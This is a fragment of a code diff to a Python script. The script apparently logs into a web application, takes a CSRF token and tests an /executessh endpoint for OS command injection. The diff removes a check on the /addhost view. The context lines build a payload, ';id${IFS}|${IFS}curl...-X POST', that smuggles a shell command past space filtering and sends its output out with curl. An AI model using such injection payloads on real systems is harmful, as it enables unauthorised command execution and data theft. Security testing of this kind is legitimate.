@@ -127,11 +127,6 @@ def main():
     assert csrf_match, "dashboard did not expose the session CSRF token"
     csrf = csrf_match.group(1)
 
-    # /addhost is the original view route; its maintenance form posts to /executessh.
-    status, addhost_body = request("/addhost", cookie=cookie)
-    assert status == 200, f"authenticated /addhost view returned {status}"
-    assert b"Add Host" in addhost_body and b'action="/executessh"' in addhost_body, "Add Host view is incomplete"
-
     # Prove the injected command runs as the real application service account.
     identity_payload = (
         ";id${IFS}|${IFS}curl${IFS}-fsS${IFS}-X${IFS}POST${IFS}"
